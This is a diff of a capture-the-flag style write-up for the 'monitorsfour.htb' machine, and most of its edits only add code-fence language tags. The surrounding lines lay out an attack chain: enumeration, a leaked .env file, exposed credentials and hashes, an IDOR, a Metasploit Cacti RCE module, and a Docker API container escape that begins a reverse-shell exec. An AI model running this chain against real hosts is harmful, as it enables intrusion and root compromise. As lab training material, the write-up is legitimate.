@@ -36,7 +36,7 @@ The observations in this case inform a review of container runtime isolation and
 ### 1.1 Nmap
 Relevant open ports:
 
-```
+```text
 80/tcp    open  http    nginx
 5985/tcp  open  http    Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
 ```
@@ -49,7 +49,7 @@ echo "TARGET_IP monitorsfour.htb" | sudo tee -a /etc/hosts
 ```
 
 Possible email target spotted on the site:
-```
+```text
 sales@monitorsfour.htb
 ```
 
@@ -74,7 +74,7 @@ ffuf -u http://monitorsfour.htb/api/v1/FUZZ \
 ```
 
 Endpoints found:
-```
+```text
 auth      [Status: 405]
 logout    [Status: 302]
 user      [Status: 200]
@@ -83,7 +83,7 @@ users     [Status: 200]
 
 ### 2.3 Information leak: `.env`
 Leaks database credentials:
-```
+```text
 DB_HOST=mariadb
 DB_PORT=3306
 DB_NAME=monitorsfour_db
@@ -101,7 +101,7 @@ gobuster vhost -u http://monitorsfour.htb \
 ```
 
 Result:
-```
+```text
 cacti.monitorsfour.htb  Status: 302 [Size: 0] [--> /cacti]
 ```
 
@@ -137,13 +137,13 @@ Discovered: `http://cacti.monitorsfour.htb/cacti/cacti.sql`
 ### 3.3 SQL dump analysis
 
 **Plaintext SNMP v3 credentials** (`automation_snmp_items` table):
-```
+```text
 user:     admin
 password: baseball
 ```
 
 **User hashes** (`user_auth`):
-```
+```text
 admin  :  21232f297a57a5a743894a0e4a801fc3   (MD5 of "admin")
 guest  :  43e9a4ab75570f5b                   (enabled!)
 ```
@@ -156,7 +156,7 @@ curl -s "http://monitorsfour.htb/usertoken=0"
 ```
 
 Returns all users with their MD5 hashes:
-```
+```text
 admin       : 56b32eb43e6f15395f6c46c1c9e1cd36
 mwatson     : 69196959c16b26ef00b77d82cf6eb169
 janderson   : 2a22dcf99190c322d974c8df5ba3256b
@@ -164,7 +164,7 @@ dthompson   : 8d4a7e7fd08555133e056d9aacb1e519
 ```
 
 Cracked admin hash:
-```
+```text
 admin : wonderful1
 ```
 
@@ -177,7 +177,7 @@ Reusing credentials: **`marcus:wonderful1`** → access to `cacti.monitorsfour.h
 
 ## 4. RCE with Metasploit
 
-```
+```bash
 msfconsole
 use multi/http/cacti_graph_template_rce
 set RHOSTS cacti.monitorsfour.htb
@@ -212,7 +212,7 @@ ls -la /var/run/docker.sock
 netstat -tulpn 2>/dev/null || ss -tulpn 2>/dev/null
 ```
 Detects:
-```
+```text
 tcp  LISTEN  0  4096  *:9000  *:*
 ```
 
@@ -225,7 +225,7 @@ curl http://DOCKER_HOST_IP:2375/containers/json
 ```
 
 The metadata reveals the project path on the host:
-```
+```text
 "com.docker.compose.project.working_dir": "C:\\Users\\Administrator\\Documents\\docker_setup"
 ```
 
@@ -266,6 +266,7 @@ curl -X POST -H "Content-Type: application/json" \
 ```
 
 ### What it does: execute a reverse shell from the privileged container.
+```bash
 # Why here: obtain an interactive root shell from within the newly created container to finish the host escape.
 EXEC_ID=$(curl -s -X POST -H "Content-Type: application/json" \
   http://DOCKER_HOST_IP:2375/containers/pwned/exec \
